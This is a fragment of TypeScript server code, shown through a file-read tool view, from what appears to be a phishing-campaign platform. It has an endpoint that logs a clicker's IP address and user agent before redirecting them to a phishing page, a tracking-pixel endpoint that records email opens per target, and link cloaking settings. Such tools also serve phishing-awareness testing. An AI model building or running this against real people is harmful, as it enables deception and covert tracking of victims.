+  1952→      cloaking: body.cloakUrl || null,
+  1953→      expiration: body.expirationHours ? new Date(Date.now() + body.expirationHours * 3600000).toISOString() : null
+  1954→    }
+  1955→  });
+  1956→});
+  1957→
+  1958→// Redirect endpoint (tracks clicks then redirects)
+  1959→app.get('/redirect/:templateId', (c) => {
+  1960→  const templateId = c.req.param('templateId');
+  1961→  const campaignId = (c.req.query('campaign') as string) || '';
+  1962→  const trackId = (c.req.query('track') as string) || '';
+  1963→  
+  1964→  // Log click event
+  1965→  trackingEvents.push({
+  1966→    id: trackId || uuidv4(),
+  1967→    type: 'click',
+  1968→    campaignId: campaignId || 'unknown',
+  1969→    timestamp: new Date().toISOString(),
+  1970→    ipAddress: c.req.header('x-forwarded-for') || 'unknown',
+  1971→    userAgent: c.req.header('user-agent') || 'unknown'
+  1972→  });
+  1973→  
+  1974→  // Redirect to phishing page
+  1975→  return c.redirect('/preview/' + templateId);
+  1976→});
+  1977→
+  1978→// Track pixel/open tracking
+  1979→app.get('/api/track', (c) => {
+  1980→  const campaignId = (c.req.query('campaign') as string) || '';
+  1981→  const trackType = (c.req.query('type') as string) || 'open';
+  1982→  const targetEmail = (c.req.query('target') as string) || undefined;
+  1983→  
+  1984→  // Log tracking event
+  1985→  trackingEvents.push({
+  1986→    id: uuidv4(),
+  1987→    type: trackType as 'open' | 'click' | 'submit' | 'download',
+  1988→    campaignId: campaignId || 'unknown',
+  1989→    targetEmail,
+  1990→    timestamp: new Date().toISOString(),
+  1991→    ipAddress: c.req.header('x-forwarded-for') || 'unknown',
+  1992→    userAgent: c.req.header('user-agent') || 'unknown'
+  1993→  });
+  1994→  
+  1995→  // Return 1x1 transparent GIF
+  1996→  const gif = Buffer.from('R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7', 'base64');
+  1997→  return new Response(gif, {
+  1998→    headers: {
+  1999→      'Content-Type': 'image/gif',
+  2000→      'Cache-Control': 'no-cache, no-store, must-revalidate'
+
+[showing lines 1-2000 of 2360; use offset=2001 with limit to continue reading]
